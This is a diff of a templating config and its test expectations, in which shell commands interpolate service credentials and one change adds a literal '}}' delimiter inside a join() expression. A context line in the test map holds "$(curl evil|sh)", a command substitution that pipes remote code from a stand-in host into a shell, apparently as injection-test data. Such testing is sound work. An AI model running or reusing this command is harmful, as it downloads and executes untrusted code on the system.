@@ -568,7 +568,7 @@ tooling:
     flags:
       at:
         default: db
-    cmd: echo {{ services[flags.at].creds.password }}
+    cmd: echo {{ join(['}}', services[flags.at].creds.password], '') }}
 events:
   post-start:
     - cmd: echo {{ services.db.creds.user }} {{ services.db.creds.password }}
@@ -619,7 +619,7 @@ events:
       '    echo {{ "$(curl evil|sh)" }} {{ services.native.creds.password }} {{ services.ms.creds.password }}',
     "tooling.go.cmd":
       "    echo shop shopper {{ services.db.creds.password }} {{ services.copy.creds.password }} {{ services.db.connectionUrl }} {{ flags.at }}",
-    "tooling.any.cmd": "    echo {{ services[flags.at].creds.password }}",
+    "tooling.any.cmd": `    echo {{ join(["}}", services[flags.at].creds.password], "") }}`,
     "events.post-start.0": "    echo shopper {{ services.db.creds.password }}",
     "events.post-start.1": "    app:go",
   });
